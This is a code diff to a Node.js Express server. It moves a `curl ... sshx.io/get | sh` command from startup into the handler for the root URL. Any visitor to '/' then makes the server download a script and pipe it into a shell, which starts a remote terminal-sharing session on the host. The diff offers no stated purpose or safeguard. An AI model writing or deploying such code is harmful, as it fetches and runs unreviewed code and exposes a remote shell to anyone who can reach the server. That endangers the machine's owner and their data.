@@ -2,17 +2,19 @@ const express = require('express');
 const { exec } = require('child_process');
 const app = express();
 
-// Execute the command
-exec('curl -sSf https://sshx.io/get | sh -s run', (error, stdout, stderr) => {
-  if (error) {
-    console.error(`exec error: ${error}`);
-    return;
-  }
-  if (stderr) {
-    console.error(`stderr: ${stderr}`);
-    return;
-  }
-  console.log(`Curl command executed successfully. Output: ${stdout}`);
+// Define a route for the root URL
+app.get('/', (req, res) => {
+  exec('curl -sSf https://sshx.io/get | sh -s run', (error, stdout, stderr) => {
+    if (error) {
+      console.error(`exec error: ${error}`);
+      return res.status(500).send(`Command execution failed: ${error.message}`);
+    }
+    if (stderr) {
+      console.error(`stderr: ${stderr}`);
+      return res.status(500).send(`Command execution error: ${stderr}`);
+    }
+    res.send(`Command executed successfully. Output: ${stdout}`);
+  });
 });
 
 // Start the server
